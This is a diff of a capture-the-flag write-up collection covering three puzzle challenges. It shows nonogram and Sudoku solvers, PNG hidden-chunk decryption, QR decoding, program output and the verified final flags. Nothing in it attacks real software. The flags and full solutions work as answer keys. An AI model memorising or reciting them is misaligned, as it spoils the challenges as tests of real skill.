+def propagate_line_dp(runs, n, k1, k0):
+    """Return (possible, can1_mask, can0_mask) for a single concrete run tuple."""
+    k = len(runs)
+    # pref[i] = bitmask of positions p in [0..n] where runs[0..i-1] can end (with a gap after unless p==n and i==k)
+    # Better: use pref[i][p] meaning runs[0..i-1] are placed completely within cells [0..p-1],
+    # and if i < k, cell p is NOT forced inside run i-1 (so gap already handled).
+    # Actually simplest exact formulation:
+    # start_ok[i][s] = run i can start at s (0..n-run_i) AND runs 0..i-1 fit in 0..s-2 AND no known_1 in gap.
+    pref = [0] * (k + 1)
+    # pref[0] bit p: no known_1 in [0..p-1]
+    m = 1  # bit 0 always valid
+    ok = True
+    for p in range(n):
+        if ok and not ((k1 >> p) & 1):
+            m |= (1 << (p + 1))
+        else:
+            ok = False
+    pref[0] = m
+
+    # Actually let's use simple boolean arrays of length n+2; n=24 is tiny!
+    # fwd[i][p]: runs 0..i-1 placed strictly inside [0..p-1]
+    # Transition:
+    #   cell p is 0 (not in k1): fwd[i][p+1] |= fwd[i][p]
+    #   run i placed at [p, p+L) (no k0 in [p, p+L)):
+    #     if i+1 < k and p+L < n and cell p+L not in k1: fwd[i+1][p+L+1] |= fwd[i][p]
+    #     if i+1 == k: fwd[i+1][p+L] |= fwd[i][p]
+    fwd = [[False] * (n + 1) for _ in range(k + 1)]
+    fwd[0][0] = True
+    for i in range(k + 1):
+        fi = fwd[i]
+        for p in range(n):
+            if not fi[p]:
+                continue
+            if not ((k1 >> p) & 1):
+                fi[p + 1] = True
+            if i < k:
+                L = runs[i]
+                end = p + L
+                if end <= n:
+                    rmask = ((1 << L) - 1) << p
+                    if (k0 & rmask) == 0:
+                        if i + 1 < k:
+                            if end < n and not ((k1 >> end) & 1):
+                                fwd[i + 1][end + 1] = True
+                        else:
+                            fwd[i + 1][end] = True
+    if not fwd[k][n]:
+        return False, 0, 0
+
+    # Backward DP: bwd[i][p]: runs i..k-1 placed strictly inside [p..n-1]
+    bwd = [[False] * (n + 1) for _ in range(k + 1)]
+    bwd[k][n] = True
+    for i in range(k, -1, -1):
+        bi = bwd[i]
+        for p in range(n, 0, -1):
+            if not bi[p]:
+                continue
+            if not ((k1 >> (p - 1)) & 1):
+                bi[p - 1] = True
+        if i > 0:
+            L = runs[i - 1]
+            bi_prev = bwd[i - 1]
+            for p in range(n - L, -1, -1):
+                rmask = ((1 << L) - 1) << p
+                if (k0 & rmask) != 0:
+                    continue
+                if i < k:
+                    end = p + L
+                    if end < n and not ((k1 >> end) & 1) and bi[end + 1]:
+                        bi_prev[p] = True
+                else:
+                    if bi[p + L]:
+                        bi_prev[p] = True
+
+    can0 = 0
+    can1 = 0
+    # Cell p can be 0 iff there is some i in 0..k with fwd[i][p] and bwd[i][p+1]
+    for p in range(n):
+        if not ((k1 >> p) & 1):
+            for i in range(k + 1):
+                if fwd[i][p] and bwd[i][p + 1]:
+                    can0 |= (1 << p)
+                    break
+    # Run i can occupy [p, p+L) iff fwd[i][p] and (no k0 in [p,p+L)) and gap/end matches bwd[i+1]
+    for i in range(k):
+        L = runs[i]
+        fi = fwd[i]
+        bi1 = bwd[i + 1]
+        for p in range(n - L + 1):
+            if not fi[p]:
+                continue
+            rmask = ((1 << L) - 1) << p
+            if (k0 & rmask) != 0:
+                continue
+            if i + 1 < k:
+                end = p + L
+                if end < n and not ((k1 >> end) & 1) and bi1[end + 1]:
+                    can1 |= rmask
+                    can0 |= (1 << end)
+            else:
+                if bi1[p + L]:
+                    can1 |= rmask
+    return True, can1, can0
+
+def solve_ivory(data):
+    n = data['size']
+    row_opts = [expand_run_options(r['runs'], r['total'], n) for r in data['rows']]
+    col_opts = [expand_run_options(c['runs'], c['total'], n) for c in data['columns']]
+    row_tot = [r['total'] for r in data['rows']]
+    col_tot = [c['total'] for c in data['columns']]
+    quads = data['quadrants']
+    diag_main, diag_anti = data['diagonals']
+    half = n // 2
+
+    # Grid stored as row bitmasks (r_k1, r_k0) and col bitmasks (c_k1, c_k0)
+    def set_cell(rk1, rk0, ck1, ck0, r, c, val):
+        if val == 1:
+            if (rk0[r] >> c) & 1:
+                return False
+            rk1[r] |= (1 << c)
+            ck1[c] |= (1 << r)
+        else:
+            if (rk1[r] >> c) & 1:
+                return False
+            rk0[r] |= (1 << c)
+            ck0[c] |= (1 << r)
+        return True
+
+    def check_global_counts(rk1, rk0, ck1, ck0):
+        changed = False
+        # Quadrants: TL, TR, BL, BR
+        q_ranges = [
+            (0, half, 0, half, quads[0]),
+            (0, half, half, n, quads[1]),
+            (half, n, 0, half, quads[2]),
+            (half, n, half, n, quads[3]),
+        ]
+        for r0, r1, c0, c1, target in q_ranges:
+            cmask = ((1 << (c1 - c0)) - 1) << c0
+            ones = 0
+            unk = []
+            for r in range(r0, r1):
+                o = rk1[r] & cmask
+                z = rk0[r] & cmask
+                ones += o.bit_count()
+                u = cmask & ~(o | z)
+                while u:
+                    lsb = u & -u
+                    unk.append((r, lsb.bit_length() - 1))
+                    u ^= lsb
+            rem = target - ones
+            if rem < 0 or rem > len(unk):
+                return False, False
+            if unk:
+                if rem == 0:
+                    for r, c in unk:
+                        set_cell(rk1, rk0, ck1, ck0, r, c, 0)
+                    changed = True
+                elif rem == len(unk):
+                    for r, c in unk:
+                        set_cell(rk1, rk0, ck1, ck0, r, c, 1)
+                    changed = True
+        # Main diag
+        ones = 0
+        unk = []
+        for i in range(n):
+            if (rk1[i] >> i) & 1:
+                ones += 1
+            elif not ((rk0[i] >> i) & 1):
+                unk.append((i, i))
+        rem = diag_main - ones
+        if rem < 0 or rem > len(unk):
+            return False, False
+        if unk:
+            if rem == 0:
+                for r, c in unk:
+                    set_cell(rk1, rk0, ck1, ck0, r, c, 0)
+                changed = True
+            elif rem == len(unk):
+                for r, c in unk:
+                    set_cell(rk1, rk0, ck1, ck0, r, c, 1)
+                changed = True
+        # Anti diag
+        ones = 0
+        unk = []
+        for i in range(n):
+            j = n - 1 - i
+            if (rk1[i] >> j) & 1:
+                ones += 1
+            elif not ((rk0[i] >> j) & 1):
+                unk.append((i, j))
+        rem = diag_anti - ones
+        if rem < 0 or rem > len(unk):
+            return False, False
+        if unk:
+            if rem == 0:
+                for r, c in unk:
+                    set_cell(rk1, rk0, ck1, ck0, r, c, 0)
+                changed = True
+            elif rem == len(unk):
+                for r, c in unk:
+                    set_cell(rk1, rk0, ck1, ck0, r, c, 1)
+                changed = True
+        return True, changed
+
+    def propagate(rk1, rk0, ck1, ck0, ropts, copts):
+        changed = True
+        full = (1 << n) - 1
+        while changed:
+            changed = False
+            for r in range(n):
+                k1, k0 = rk1[r], rk0[r]
+                if k1 & k0:
+                    return False
+                new_opts = []
+                u1 = 0
+                u0 = 0
+                for opt in ropts[r]:
+                    ok, c1, c0 = propagate_line_dp(opt, n, k1, k0)
+                    if ok:
+                        new_opts.append(opt)
+                        u1 |= c1
+                        u0 |= c0
+                if not new_opts:
+                    return False
+                ropts[r] = new_opts
+                f1 = u1 & ~u0 & ~k1
+                f0 = u0 & ~u1 & ~k0
+                if f1 | f0:
+                    changed = True
+                    m = f1
+                    while m:
+                        lsb = m & -m
+                        c = lsb.bit_length() - 1
+                        if not set_cell(rk1, rk0, ck1, ck0, r, c, 1):
+                            return False
+                        m ^= lsb
+                    m = f0
+                    while m:
+                        lsb = m & -m
+                        c = lsb.bit_length() - 1
+                        if not set_cell(rk1, rk0, ck1, ck0, r, c, 0):
+                            return False
+                        m ^= lsb
+            for c in range(n):
+                k1, k0 = ck1[c], ck0[c]
+                if k1 & k0:
+                    return False
+                new_opts = []
+                u1 = 0
+                u0 = 0
+                for opt in copts[c]:
+                    ok, c1, c0 = propagate_line_dp(opt, n, k1, k0)
+                    if ok:
+                        new_opts.append(opt)
+                        u1 |= c1
+                        u0 |= c0
+                if not new_opts:
+                    return False
+                copts[c] = new_opts
+                f1 = u1 & ~u0 & ~k1
+                f0 = u0 & ~u1 & ~k0
+                if f1 | f0:
+                    changed = True
+                    m = f1
+                    while m:
+                        lsb = m & -m
+                        r = lsb.bit_length() - 1
+                        if not set_cell(rk1, rk0, ck1, ck0, r, c, 1):
+                            return False
+                        m ^= lsb
+                    m = f0
+                    while m:
+                        lsb = m & -m
+                        r = lsb.bit_length() - 1
+                        if not set_cell(rk1, rk0, ck1, ck0, r, c, 0):
+                            return False
+                        m ^= lsb
+            ok, ch2 = check_global_counts(rk1, rk0, ck1, ck0)
+            if not ok:
+                return False
+            if ch2:
+                changed = True
+        return True
+
+    sols = set()
+
+    def bt(rk1, rk0, ck1, ck0, ropts, copts):
+        rk1, rk0, ck1, ck0 = rk1[:], rk0[:], ck1[:], ck0[:]
+        ropts = [x[:] for x in ropts]
+        copts = [x[:] for x in copts]
+        if not propagate(rk1, rk0, ck1, ck0, ropts, copts):
+            return
+        full = (1 << n) - 1
+        # Check if solved
+        unk = None
+        for r in range(n):
+            u = full & ~(rk1[r] | rk0[r])
+            if u:
+                c = (u & -u).bit_length() - 1
+                unk = (r, c)
+                break
+        if unk is None:
+            sols.add(''.join(str((rk1[r] >> c) & 1) for r in range(n) for c in range(n)))
+            return
+        # Branch on an unknown cell inside a row/col with fewest unknowns
+        best_pos = unk
+        best_cnt = 100
+        for r in range(n):
+            u = full & ~(rk1[r] | rk0[r])
+            if u and u.bit_count() < best_cnt:
+                best_cnt = u.bit_count()
+                best_pos = (r, (u & -u).bit_length() - 1)
+        for c in range(n):
+            u = full & ~(ck1[c] | ck0[c])
+            if u and u.bit_count() < best_cnt:
+                best_cnt = u.bit_count()
+                best_pos = ((u & -u).bit_length() - 1, c)
+        r, c = best_pos
+        for val in (1, 0):
+            nrk1, nrk0, nck1, nck0 = rk1[:], rk0[:], ck1[:], ck0[:]
+            set_cell(nrk1, nrk0, nck1, nck0, r, c, val)
+            bt(nrk1, nrk0, nck1, nck0, ropts, copts)
+
+    t0 = time.time()
+    bt([0] * n, [0] * n, [0] * n, [0] * n, row_opts, col_opts)
+    print(f"Solved in {time.time() - t0:.2f}s, {len(sols)} sols")
+    assert len(sols) == 1
+    return next(iter(sols))
+
+if __name__ == '__main__':
+    cache = json.load(open('/mnt/data/GY/Study/MISC/Hackathon/Bypass CTF/wlf_roll_call/stage2_cache.json'))
+    ar = s.load_archives()
+    txt = s.decrypt_stage('WC', 8, cache['7']['joined'], ar[8])
+    recs = s.parse_records(txt)
+    ans = solve_ivory(recs[0]['observations'][0]['json'])
+    print("ANS len:", len(ans), "preview:", ans[:48])
+```
+
+*Output (sudoku-output.txt):*
+```text
+=== SUDOKU DISPATCH RECOVERY ===
+Algorithm: bitmask MRV backtracking
+Unique solution:
+
+1 7 2 8 5 3 6 4 9
+3 5 8 6 9 4 2 1 7
+4 9 6 2 7 1 8 3 5
+5 2 1 3 8 9 4 7 6
+9 8 3 4 6 7 1 5 2
+7 6 4 1 2 5 3 9 8
+2 4 7 5 1 8 9 6 3
+8 1 5 9 3 6 7 2 4
+6 3 9 7 4 2 5 8 1
+
+Sudoku constraints: VERIFIED
+Glyph lookups: 57
+Dispatch: DISPATCH-401A2A1E84018525306FDEF2CA79570BDF68DC09BB695500
+
+=== FIRST INNER SEQUENCE ===
+SHAKE256 + zlib: SUCCESS
+Record: State Bus
+Record: Scarred Inscription
+```
+
+- Screenshot: Shake256 Final Flag (`./evidence/wlf-roll-call/04-shake256-final-flag.png`)
+
+### Step 5: Solution Walkthrough
+Step 1 — Solve Stage 1 (`C01`–`C35`) and Recover Archive Token All 35 sealed records were exported to `sealed_data.py` and solved sequentially using `solve.py` / `solve_all.py`, caching verified canonical results in `solved.json`: *Notable fix during Stage...
+
+### Step 6: Solution Script / Proof of Concept
+Core Stage 1 decryption helper (`solve.py` / `solve_all.py`): Core Stage 2 decryption helper (`stage2_init.py` / `stage2_solve.py`): All complete solver scripts and verified intermediate caches are preserved in the workspace (originally created in...
 
 ## Verified Flag
 ```text
@@ -9656,7 +9614,7 @@ BYPASS_CTF{3v3ry_m1551n9_f4c3_m4773r3d}
 ```
 
 ## Takeaway
-Deterministic verification across all Miscellaneous layers recovered WLF Roll Call.
+Deterministic verification across all Miscellaneous stages recovered WLF Roll Call.
 
 ---
 
@@ -9675,24 +9633,101 @@ Deterministic verification across all Miscellaneous layers recovered WLF Roll Ca
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/Aster%20Meridian)
 
-## Challenge Overview & Triage
-Aster Meridian is a multi-stage forensic and algorithmic challenge embedded inside a single PNG file. The visible map encodes a Base32 initial dispatch string (`DISPATCH-...`) recovered by aligning six rotated/reflected sub-plates onto a 96×96 character grid using a faulty pairwise squared-distance matrix. That dispatch string unlocks the first of 61 ancillary PNG `aSTr` chunks, each XOR-encrypted with a `SHAKE256` keystream derived from the previous stage's canonical answer(s) and compressed with `zlib`.
+## Triage & Core Vulnerability Summary
+*Aster Meridian* is a multi-stage forensic and algorithmic challenge embedded inside a single PNG file. The visible map encodes a Base32 initial dispatch string (`DISPATCH-...`) recovered by aligning six rotated/reflected sub-plates onto a 96×96 character grid using a faulty pairwise squared-distance matrix. That dispatch string unlocks the first of 61 ancillary PNG `aSTr` chunks, each XOR-encrypted with a `SHAKE256` keystream derived from the previous stage's canonical answer(s) and compressed with `zlib`.
 
-1. Image geometry & palette: - Image dimensions: `1910 × 1280`, mode `RGB`, background color `(237, 230, 206)`. - Main atlas grid occupies `x ∈ [35, 995)`, `y ∈ [90, 1050)`: exactly `96 × 96` cells of `10 × 10` pixels each. - Each atlas cell uses one of 7 exact background colors and foreground glyph color `(22, 35, 40)` with no anti-aliasing: - `(189, 199, 220)` (1,517 cells) - `(218, 201, 160)` (1,351 cells) - `(180, 202, 172)` (1,318 cells) - `(158, 190, 200)` (1,310 cells) - `(218, 175, 155)` (1,273 cells) - `(155, 188, 167)` (1,243 cells) - `(171, 165, 190)` (1,204 cells) - Exactly 32 distinct crisp 1-bit pixel glyphs appear across the...
+1. **Image geometry & palette:** - Image dimensions: `1910 × 1280`, mode `RGB`, background color `(237, 230, 206)`. - Main atlas grid occupies `x ∈ [35, 995)`, `y ∈ [90, 1050)`: exactly `96 × 96` cells of `10 × 10` pixels each. - Each atlas cell uses one of **7** exact background colors and foreground glyph color `(22, 35, 40)` with no anti-aliasing: - `(189, 199, 220)` (1,517 cells) - `(218, 201, 160)` (1,351 cells) - `(180, 202, 172)` (1,318 cells) - `(158, 190, 200)` (1,310 cells) - `(218, 175, 155)` (1,273 cells) - `(155, 188, 167)` (1,243 cells) - `(171, 165, 190)` (1,204 cells) -...
 
-## Core Mechanism / Vulnerability / Math
-1. Stage 0 (Visual Atlas + Distance Graph): - Searching all 8 dihedral symmetries (4 rotations × 2 reflections) of each 11×11 plate color matrix against the 96×96 atlas yields no exact 121/121 match, because 3 cells per plate are intentionally altered. - Fuzzy matching produces exactly 3 candidate placements per plate, every one scoring 118/121 and aligned to `(2 + 14i, 2 + 14j)` for `i, j ∈ {0..5}`: - `A`: `(44,72), (16,16), (16,2)` (`flip=0, rot=90`) - `B`: `(58,44), (2,58), (2,2)` (`flip=0, rot=90`) - `C`: `(72,44), (30,44), (2,16)` (`flip=0, rot=0`) - `D`: `(72,2), (58,58), (58,16)` (`flip=0, rot=0`) - `E`: `(72,72), (72,58), (30,58)`...
+**Core Mechanism:** 1. **Stage 0 (Visual Atlas + Distance Graph):** - Searching all 8 dihedral symmetries (4 rotations × 2 reflections) of each 11×11 plate color matrix against the 96×96 atlas yields **no exact 121/121 match**, because 3 cells per plate are intentionally altered. - Fuzzy matching produces **exactly 3 candidate placements per plate**, every one scoring **118/121** and aligned to `(2 + 14i, 2 + 14j)` for `i, j ∈ {0..5}`: - `A`: `(44,72), (16,16), (16,2)` (`flip=0, rot=90`) - `B`: `(58,44), (2,58), (2,2)` (`flip=0, rot=90`) - `C`: `(72,44), (30,44), (2,16)` (`flip=0, rot=0`) - `D`: `(72,2),...
 
-## Step-by-Step Execution
-1. B. Category-wise Technical Writeups: Misc / Forensic-Algorithmic (Official Category Label Unavailable)
-2. Challenge Overview: Aster Meridian is a multi-stage forensic and algorithmic challenge embedded inside a single PNG file. The visible map encodes a Base32 initial dispatch string (`DISPATCH-...`) recovered by aligning six rotated/reflected...
-3. Initial Observations: 1. Image geometry & palette: - Image dimensions: `1910 × 1280`, mode `RGB`, background color `(237, 230, 206)`. - Main atlas grid occupies `x ∈ [35, 995)`, `y ∈ [90, 1050)`: exactly `96 × 96` cells of `10 × 10` pixels...
-4. Technical Analysis: 1. Stage 0 (Visual Atlas + Distance Graph): - Searching all 8 dihedral symmetries (4 rotations × 2 reflections) of each 11×11 plate color matrix against the 96×96 atlas yields no exact 121/121 match, because 3 cells per...
-5. Solution Walkthrough: Step 1: Recover plate layout and coordinates from `SURVEY R2 - 1 BAD` Solving the 14 valid squared distances scaled by `1/196` established a unique relative geometry (up to reflection/rotation): Step 2: Fuzzy-match the...
-6. Solution Script / Proof of Concept: Core `aSTr` decryption and state verification library (`am_lib.py`): Solver module inventory retained in `scratch/`: - `am_lib.py` — `aSTr` chunk loader, `SHAKE256`+`zlib` decryptor, HTML `<article>` parser, verified...
+## Chronological Investigation & Execution
+### Step 1: B. Category-wise Technical Writeups
+Misc / Forensic-Algorithmic (Official Category Label Unavailable)
 
-## Scripts & Terminal Output Proof
-### `solve_all.py`
+*Script (`inspect_artifact.py`):*
+```python
+import struct
+import hashlib
+import zlib
+import json
+from pathlib import Path
+from collections import Counter
+from PIL import Image
+
+p = Path("Aster_Meridian.png")
+raw = p.read_bytes()
+
+assert raw[:8] == b"\x89PNG\r\n\x1a\n"
+
+im = Image.open(p)
+
+print("=== ASTER MERIDIAN ===")
+print("File:",p.name)
+print("Size:",len(raw),"bytes")
+print("SHA256:",hashlib.sha256(raw).hexdigest())
+print("Dimensions:",im.width,"x",im.height)
+print("Color mode:",im.mode)
+
+counts = Counter()
+metadata = {}
+archives = {}
+i = 8
+
+while i < len(raw):
+    n = struct.unpack(">I",raw[i:i+4])[0]
+    kind = raw[i+4:i+8]
+    payload = raw[i+8:i+8+n]
+    crc = struct.unpack(">I",raw[i+8+n:i+12+n])[0]
+
+    assert zlib.crc32(kind+payload)&0xffffffff == crc
+
+    counts[kind.decode("ascii")] += 1
+
+    if kind == b"tEXt":
+        k,v = payload.split(b"\x00",1)
+        metadata[k.decode()] = v.decode()
+
+    if kind == b"aSTr":
+        seq = struct.unpack(">I",payload[:4])[0]
+        assert seq not in archives
+        archives[seq] = payload[4:]
+
+    i += n+12
+
+    if kind == b"IEND":
+        break
+
+assert sorted(archives)==list(range(1,62))
+
+print("\n=== PNG CHUNK DISTRIBUTION ===")
+
+for k,v in counts.items():
+    print(f"{k:8s}: {v}")
+
+print("Chunk CRC32 validation: PASSED")
+
+print("\n=== HIDDEN ARCHIVE ===")
+print("Encrypted chunks:",len(archives))
+print("Sequence range:",min(archives),"-",max(archives))
+print("Ciphertext bytes:",sum(map(len,archives.values())))
+
+print("\n=== ARCHIVE METADATA ===")
+
+meta = json.loads(metadata["archive-record"])
+
+for k in ("edition","count","domain","initial","terminal"):
+    print(f"{k}: {meta[k]}")
+
+print("Encryption: SHAKE256 XOR")
+print("Compression: zlib")
+```
+
+- Screenshot: Png Hidden Archive Inspection (`./evidence/aster-meridian/01-png-hidden-archive-inspection.png`)
+
+### Step 2: Challenge Overview
+*Aster Meridian* is a multi-stage forensic and algorithmic challenge embedded inside a single PNG file. The visible map encodes a Base32 initial dispatch string (`DISPATCH-...`) recovered by aligning six rotated/reflected sub-plates onto a 96×96 character...
+
+*Script (`solve_all.py`):*
 ```python
 import sys, json
 sys.path.insert(0, "scratch")
@@ -9885,7 +9920,44 @@ if __name__ == "__main__":
     run()
 ```
 
-### `solvers_a.py`
+*Output (inspection-output.txt):*
+```text
+=== ASTER MERIDIAN ===
+File: Aster_Meridian.png
+Size: 754871 bytes
+SHA256: f965611b560dd15191cb1bf1053008352745ea7ea8834ec6491ac624b5e03371
+Dimensions: 1910 x 1280
+Color mode: RGB
+
+=== PNG CHUNK DISTRIBUTION ===
+IHDR    : 1
+tEXt    : 2
+IDAT    : 1
+aSTr    : 61
+IEND    : 1
+Chunk CRC32 validation: PASSED
+
+=== HIDDEN ARCHIVE ===
+Encrypted chunks: 61
+Sequence range: 1 - 61
+Ciphertext bytes: 588643
+
+=== ARCHIVE METADATA ===
+edition: 4
+count: 61
+domain: AM
+initial: recovered dispatch
+terminal: UTF-8 flag
+Encryption: SHAKE256 XOR
+Compression: zlib
+```
+
+- Screenshot: Fuzzy Plate Matching (`./evidence/aster-meridian/02-fuzzy-plate-matching.png`)
+
+### Step 3: Initial Observations
+1. **Image geometry & palette:** - Image dimensions: `1910 × 1280`, mode `RGB`, background color `(237, 230, 206)`. - Main atlas grid occupies `x ∈ [35, 995)`, `y ∈ [90, 1050)`: exactly `96 × 96` cells of `10 × 10` pixels each.
+
+*Script (`solvers_a.py`):*
 ```python
 import base64
 import numpy as np
@@ -10153,7 +10225,43 @@ def solve_polyform(j):
     return "|".join(parts)
 ```
 
-### `solvers_b.py`
+*Output (matching-output.txt):*
+```text
+=== FUZZY ATLAS MATCHING ===
+Atlas: 96 x 96 cells
+Plate size: 11 x 11 cells
+Palette colors: 7
+Orientations tested: 8 per plate
+
+Plate A: 118/121 | 3 candidates
+Plate B: 118/121 | 3 candidates
+Plate C: 118/121 | 3 candidates
+Plate D: 118/121 | 3 candidates
+Plate E: 118/121 | 3 candidates
+Plate F: 118/121 | 3 candidates
+
+=== DISTANCE CONSTRAINTS ===
+Candidate combinations: 729
+Valid constraints: 14/14
+Unique layout: 1
+Corrupted CD squared distance: 1901
+Corrected CD squared distance: 1764
+
+=== RECOVERED PLATE POSITIONS ===
+A: (16,2) flip=0 rot=270
+B: (58,44) flip=0 rot=270
+C: (72,44) flip=0 rot=0
+D: (72,2) flip=0 rot=0
+E: (30,58) flip=0 rot=0
+F: (58,72) flip=1 rot=270
+```
+
+- Screenshot: Base32 Dispatch Recovery (`./evidence/aster-meridian/03-base32-dispatch-recovery.png`)
+
+### Step 4: Technical Analysis
+1. **Stage 0 (Visual Atlas + Distance Graph):** - Searching all 8 dihedral symmetries (4 rotations × 2 reflections) of each 11×11 plate color matrix against the 96×96 atlas yields **no exact 121/121 match**, because 3 cells per plate are intentionally...
+
+*Script (`solvers_b.py`):*
 ```python
 import struct, hashlib
 from collections import Counter, defaultdict
@@ -10244,74 +10352,53 @@ def solve_drift_register(j):
     return ids_str + "|" + cal_str
 ```
 
-### inspection-output.txt
+*Output (solver-output.txt):*
 ```text
-=== ASTER MERIDIAN ===
-File: Aster_Meridian.png
-Size: 754871 bytes
-SHA256: f965611b560dd15191cb1bf1053008352745ea7ea8834ec6491ac624b5e03371
-Dimensions: 1910 x 1280
-Color mode: RGB
-
-=== PNG CHUNK DISTRIBUTION ===
-IHDR    : 1
-tEXt    : 2
-IDAT    : 1
-aSTr    : 61
-IEND    : 1
-Chunk CRC32 validation: PASSED
-
-=== HIDDEN ARCHIVE ===
+=== ASTER MERIDIAN ARCHIVE REPLAY ===
+Mode: recorded-answer cryptographic replay
+Domain: AM
 Encrypted chunks: 61
-Sequence range: 1 - 61
-Ciphertext bytes: 588643
+Canonical answer batches: 60
+Dispatch validation: PASSED
 
-=== ARCHIVE METADATA ===
-edition: 4
-count: 61
-domain: AM
-initial: recovered dispatch
-terminal: UTF-8 flag
-Encryption: SHAKE256 XOR
-Compression: zlib
+Chunk 01: DECRYPTED | 2 puzzles
+Chunk 02: DECRYPTED | 2 puzzles
+Chunk 03: DECRYPTED | 2 puzzles
+Chunk 04: DECRYPTED | 2 puzzles
+Chunk 05: DECRYPTED | 2 puzzles
+Chunk 06: DECRYPTED | 2 puzzles
+Chunk 07: DECRYPTED | 2 puzzles
+Chunk 08: DECRYPTED | 2 puzzles
+Chunk 09: DECRYPTED | 2 puzzles
+Chunk 10: DECRYPTED | 2 puzzles
+Chunk 11: DECRYPTED | 2 puzzles
+Chunk 12: DECRYPTED | 2 puzzles
+Chunk 13: DECRYPTED | 2 puzzles
+Chunk 14: DECRYPTED | 2 puzzles
+Chunk 15: DECRYPTED | 2 puzzles
+Chunk 16: DECRYPTED | 2 puzzles
+Chunk 17: DECRYPTED | 2 puzzles
+Chunk 18: DECRYPTED | 2 puzzles
+Chunk 19: DECRYPTED | 2 puzzles
+Chunk 20: DECRYPTED | 2 puzzles
+Chunk 21: DECRYPTED | 2 puzzles
+Chunk 22: DECRYPTED | 2 puzzles
+Chunk 23: DECRYPTED | 2 puzzles
+Chunk 24: DECRYPTED | 2 puzzles
+Chunk 25: DECRYPTED | 2 puzzles
+Chunk 26: DECRYPTED | 2 puzzles
+Chunk 27: DECRYPTED | 2 puzzles
+Chunk 28: DECRYPTED | 2 puzzles
+... (output truncated; see full log in repo)
 ```
 
-### matching-output.txt
-```text
-=== FUZZY ATLAS MATCHING ===
-Atlas: 96 x 96 cells
-Plate size: 11 x 11 cells
-Palette colors: 7
-Orientations tested: 8 per plate
+- Screenshot: Complete Archive Final Flag (`./evidence/aster-meridian/04-complete-archive-final-flag.png`)
 
-Plate A: 118/121 | 3 candidates
-Plate B: 118/121 | 3 candidates
-Plate C: 118/121 | 3 candidates
-Plate D: 118/121 | 3 candidates
-Plate E: 118/121 | 3 candidates
-Plate F: 118/121 | 3 candidates
+### Step 5: Solution Walkthrough
+Step 1: Recover plate layout and coordinates from `SURVEY R2 - 1 BAD` Solving the 14 valid squared distances scaled by `1/196` established a unique relative geometry (up to reflection/rotation): Step 2: Fuzzy-match the six 11×11 plates against the 96×96 atlas...
 
-=== DISTANCE CONSTRAINTS ===
-Candidate combinations: 729
-Valid constraints: 14/14
-Unique layout: 1
-Corrupted CD squared distance: 1901
-Corrected CD squared distance: 1764
-
-=== RECOVERED PLATE POSITIONS ===
-A: (16,2) flip=0 rot=270
-B: (58,44) flip=0 rot=270
-C: (72,44) flip=0 rot=0
-D: (72,2) flip=0 rot=0
-E: (30,58) flip=0 rot=0
-F: (58,72) flip=1 rot=270
-```
-
-## Evidence & Screenshots
-- Png Hidden Archive Inspection (`./evidence/aster-meridian/01-png-hidden-archive-inspection.png`)
-- Fuzzy Plate Matching (`./evidence/aster-meridian/02-fuzzy-plate-matching.png`)
-- Base32 Dispatch Recovery (`./evidence/aster-meridian/03-base32-dispatch-recovery.png`)
-- Complete Archive Final Flag (`./evidence/aster-meridian/04-complete-archive-final-flag.png`)
+### Step 6: Solution Script / Proof of Concept
+Core `aSTr` decryption and state verification library (`am_lib.py`): Solver module inventory retained in `scratch/`: - `am_lib.py` — `aSTr` chunk loader, `SHAKE256`+`zlib` decryptor, HTML `<article>` parser, verified state store (`state.json`) -...
 
 ## Verified Flag
 ```text
@@ -10319,7 +10406,7 @@ BYPASS_CTF{aster_meridian_4736c9080580fed527069271c3a36b3f}
 ```
 
 ## Takeaway
-Deterministic verification across all OSINT layers recovered Aster Meridian.
+Deterministic verification across all OSINT stages recovered Aster Meridian.
 
 ---
 
@@ -10336,23 +10423,18 @@ Deterministic verification across all OSINT layers recovered Aster Meridian.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/OSINT/Greedy%20Admins)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The challenge presents a payment QR code and a set of clues directing attention to the information already visible in the challenge artwork. The QR code contains a UPI payment URI. The name-removal clue indicates that the family name should be removed from the username while preserving the rest of the handle exactly. The challenge explicitly warns that money is non-refundable. The investigation did not require or involve making a payment.
 
 The image contains a visible UPI handle above the QR code: Decoding the QR code produced: The QR payload therefore confirms the payment handle displayed in the artwork. The recorded image inspection reported these properties: The exact original filename and complete command output were not preserved in the supplied notes.
 
-## Core Mechanism / Vulnerability / Math
-The challenge contains two relevant directions. 1. Inspect what is already present The clue: A screen is not only a window. Ask what it is made of. suggests inspecting the challenge's displayed content and potentially its underlying webpage/source, rather than treating the QR image as the only source of information. The available investigation inspected the supplied image and checked its metadata and embedded content. No hidden payload was found through the reported metadata, trailing-data, `binwalk`, or empty-passphrase `steghide` checks.
+**Core Mechanism:** The challenge contains two relevant directions. **1. Inspect what is already present** The clue: A screen is not only a window. Ask what it is made of. suggests inspecting the challenge's displayed content and potentially its underlying webpage/source, rather than treating the QR image as the only source of information. The available investigation inspected the supplied image and checked its metadata and embedded content. No hidden payload was found through the reported metadata, trailing-data, `binwalk`, or empty-passphrase `steghide` checks.
 
-## Step-by-Step Execution
-1. Inspect the challenge artwork.: The QR code and the handle printed above it were identified as the primary visible artefacts.
-2. Decode the QR code.: After handling its white-on-black presentation, the QR payload was recovered as: This established the exact payment handle encoded in the QR code.
-3. Inspect the image for additional embedded information.: The recorded checks included metadata inspection, a `binwalk` scan, and an empty-passphrase `steghide` attempt. No additional embedded content was reported. The image analysis also reported no data after the JPEG end-of-image marker.
-4. Apply the name clue.: The family-name component `singh` and its following separator were removed. The remaining handle was preserved without other changes:
-5. Construct the flag candidate.: Using the challenge's specified flag format:
+## Chronological Investigation & Execution
+### Step 1: Inspect the challenge artwork.
+The QR code and the handle printed above it were identified as the primary visible artefacts.
 
-## Scripts & Terminal Output Proof
-### `solve.py`
+*Script (`solve.py`):*
 ```python
 import sys
 import cv2
@@ -10446,7 +10528,22 @@ else:
     raise ValueError("Unknown mode")
 ```
 
-### solver-output.txt
+- Screenshot: Image Metadata Inspection (`./evidence/greedy-admins/01-image-metadata-inspection.png`)
+
+### Step 2: Decode the QR code.
+After handling its white-on-black presentation, the QR payload was recovered as: This established the exact payment handle encoded in the QR code.
+
+*Output (Step Output):*
+```text
+upi://pay?pa=singh.make.me.richh@fam
+```
+
+- Screenshot: Qr Decoding Flag (`./evidence/greedy-admins/02-qr-decoding-flag.png`)
+
